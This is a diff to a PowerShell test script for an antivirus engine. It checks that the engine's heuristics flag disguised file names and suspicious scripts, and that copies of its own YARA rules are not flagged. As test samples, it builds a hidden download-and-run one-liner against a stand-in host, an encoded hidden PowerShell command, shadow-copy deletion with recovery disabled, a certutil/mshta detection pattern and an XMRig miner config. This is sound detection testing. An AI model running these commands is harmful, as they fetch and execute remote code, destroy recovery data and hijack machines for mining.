@@ -11,7 +11,7 @@ function Assert-That([bool]$Condition,[string]$Message){ if(-not $Condition){ th
 $e=Initialize-YumScanEngine -Force
 Assert-That ($e.RuleCount -ge 2) 'The built-in EICAR rule and YUMRAM''s own rules load.'
 $eicar='X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*'
-Assert-That (@($e.ScanBytes('eicar.com',[Text.Encoding]::ASCII.GetBytes($eicar)) | Where-Object { $_.Threat -eq 'YUMRAM_Test_EICAR' }).Count -eq 1) 'The EICAR test file is found.'
+Assert-That (@($e.ScanBytes('eicar.com',[Text.Encoding]::ASCII.GetBytes($eicar)) | Where-Object { $_.Threat -eq 'EICAR_Test_File' }).Count -eq 1) 'The EICAR test file is found.'
 Assert-That (@($e.ScanBytes('eicar.txt',[Text.Encoding]::ASCII.GetBytes('x'+$eicar))).Count -eq 0) 'EICAR is only EICAR at offset 0.'
 
 $t=New-Object YumScan.Engine
@@ -89,20 +89,30 @@ try{
 # Heuristics (layer 4). Samples live only in memory and their words are split, so nothing on disk looks like malware.
 $hz=New-Object YumScan.Engine; $A=[Text.Encoding]::ASCII; $ps='pow'+'ershell'; $mz=[byte[]](@(0x4D,0x5A)+(,0)*200)
 function Get-HeurThreat([string]$Name,[byte[]]$Bytes){ $h=@($hz.ScanBytes($Name,$Bytes) | Where-Object { $_.Layer -eq 'heuristic' }); if($h.Count){ $h[0].Threat }else{ '' } }
-Assert-That ((Get-HeurThreat 'invoice.pdf.exe' $mz) -eq 'YUMRAM.Heur.NameTrick.DoubleExtension') 'A program named like a document is suspicious.'
-Assert-That ((Get-HeurThreat ('photo'+[char]0x202E+'gpj.exe') $mz) -eq 'YUMRAM.Heur.NameTrick.RightToLeft') 'A right-to-left trick in a file name is suspicious.'
+Assert-That ((Get-HeurThreat 'invoice.pdf.exe' $mz) -eq 'Heuristic.NameTrick.DoubleExtension') 'A program named like a document is suspicious.'
+Assert-That ((Get-HeurThreat ('photo'+[char]0x202E+'gpj.exe') $mz) -eq 'Heuristic.NameTrick.RightToLeft') 'A right-to-left trick in a file name is suspicious.'
 Assert-That ((Get-HeurThreat 'invoice.pdf.txt' $A.GetBytes('text')) -eq '') 'A plain text file with a dotted name is not.'
-Assert-That ((Get-HeurThreat 'run.bat' $A.GetBytes($ps+' -nop -w hid'+'den -c "IE'+'X (New-Object Net.Web'+'Client).Download'+'String(''http://x.test/a'')"')) -eq 'YUMRAM.Heur.Suspicious.Script') 'A hidden download-and-run one-liner is suspicious.'
-Assert-That ((Get-HeurThreat 'enc.cmd' $A.GetBytes($ps+' -NoProfile -WindowStyle Hid'+'den -e'+'nc '+('QQBCAEMA'*10))) -eq 'YUMRAM.Heur.Suspicious.Script') 'A hidden encoded PowerShell command is suspicious.'
-Assert-That ((Get-HeurThreat 'wipe.bat' $A.GetBytes('vss'+'admin dele'+'te shad'+'ows /all /quiet'+"`r`n"+'bcd'+'edit /set {default} recovery'+'enabled no')) -eq 'YUMRAM.Heur.Suspicious.Script') 'Deleting shadow copies and recovery is suspicious.'
+Assert-That ((Get-HeurThreat 'run.bat' $A.GetBytes($ps+' -nop -w hid'+'den -c "IE'+'X (New-Object Net.Web'+'Client).Download'+'String(''http://x.test/a'')"')) -eq 'Heuristic.Suspicious.Script') 'A hidden download-and-run one-liner is suspicious.'
+Assert-That ((Get-HeurThreat 'enc.cmd' $A.GetBytes($ps+' -NoProfile -WindowStyle Hid'+'den -e'+'nc '+('QQBCAEMA'*10))) -eq 'Heuristic.Suspicious.Script') 'A hidden encoded PowerShell command is suspicious.'
+Assert-That ((Get-HeurThreat 'wipe.bat' $A.GetBytes('vss'+'admin dele'+'te shad'+'ows /all /quiet'+"`r`n"+'bcd'+'edit /set {default} recovery'+'enabled no')) -eq 'Heuristic.Suspicious.Script') 'Deleting shadow copies and recovery is suspicious.'
 Assert-That ((Get-HeurThreat 'install.ps1' $A.GetBytes('irm https://get.scoop.sh | i'+'ex')) -eq '') 'A well-known installer one-liner alone is not suspicious.'
 Assert-That ((Get-HeurThreat 'admin.ps1' $A.GetBytes("Invoke-WebRequest -Uri `$u -OutFile `$f`r`nStart-Process `$f -Wait")) -eq '') 'Downloading on one line and starting on another is not suspicious.'
 Assert-That ((Get-HeurThreat 'tool.ps1' $A.GetBytes('$rx=''(?i)\bcert'+'util(\.exe)?\b.*-url'+'cache|\bmsh'+'ta\b.*http''; iwr $u | i'+'ex')) -eq '') 'A detection pattern listing these commands is not a command.'
-Assert-That ((Get-HeurThreat 'run2.bat' $A.GetBytes($ps+' -nop -w hid'+'den -c IE'+'X (New-Object Net.Web'+'Client).Download'+'String($u) # (?i) \b ||||||||||')) -eq 'YUMRAM.Heur.Suspicious.Script') 'Pattern-looking junk tacked onto a malicious line does not hide it.'
+Assert-That ((Get-HeurThreat 'run2.bat' $A.GetBytes($ps+' -nop -w hid'+'den -c IE'+'X (New-Object Net.Web'+'Client).Download'+'String($u) # (?i) \b ||||||||||')) -eq 'Heuristic.Suspicious.Script') 'Pattern-looking junk tacked onto a malicious line does not hide it.'
 $hz.UseHeuristics=$false
 Assert-That ((Get-HeurThreat 'invoice.pdf.exe' $mz) -eq '') 'Heuristics can be switched off.'
 
 # No false alarm on Windows' own programs (a sample; the full check is Tools\Compare-ScanEngines.ps1 -Clean).
+# 5.27.9: a copy of YUMRAM's own rules (or any YARA rule set) is not malware - it lists the words malware contains. A file
+# with those words outside a rule definition is still caught.
+$own=[IO.File]::ReadAllBytes((Join-Path $repoRoot 'Core\Rules\yumram-own.yar'))
+$e2=New-Object YumScan.Engine; $e2.LoadRulesText([Text.Encoding]::UTF8.GetString($own),'own')
+Assert-That (@($e2.ScanBytes('copy.yar',$own)).Count -ge 1) 'Without the rule-file check the copy would match (the test is meaningful).'
+$tmpRules=Join-Path $env:TEMP ('yum-own-rules-'+[guid]::NewGuid().ToString('N')+'.yar'); [IO.File]::WriteAllBytes($tmpRules,$own)
+try{ Assert-That (@($e2.ScanFile($tmpRules)).Count -eq 0) 'A copy of YUMRAM''s own rules is not flagged.' }finally{ Remove-Item -LiteralPath $tmpRules -Force -ErrorAction SilentlyContinue }
+$miner=Join-Path $env:TEMP ('yum-miner-'+[guid]::NewGuid().ToString('N')+'.json'); [IO.File]::WriteAllText($miner,('{"url":"strat'+'um+tcp://pool.example:3333","donate'+'-level":1,"algo":"rand'+'omx","agent":"xm'+'rig"}'))   # built at run time so this test file never looks like a miner itself
+try{ $mh=@($e2.ScanFile($miner)); Assert-That ($mh.Count -eq 1 -and $mh[0].Threat -eq 'Miner_XMRig_HiddenConfig') ('A real miner config is still caught, under the miner''s name: ' + (($mh | ForEach-Object { $_.Threat }) -join ',')) }finally{ Remove-Item -LiteralPath $miner -Force -ErrorAction SilentlyContinue }
+Assert-That (-not [YumScan.Engine]::LooksLikeRuleSource([Text.Encoding]::ASCII.GetBytes("MZ`0`0rule X {`ncondition: true"),20)) 'A program is never treated as a rule file.'
 $sh=[hashtable]::Synchronized(@{Cancel=$false})
 $sample=@(Get-ChildItem (Join-Path $env:windir 'System32') -Filter *.exe -File | Select-Object -First 150 | ForEach-Object { $_.FullName })
 $r=Invoke-YumOwnScan -Targets $sample -Shared $sh
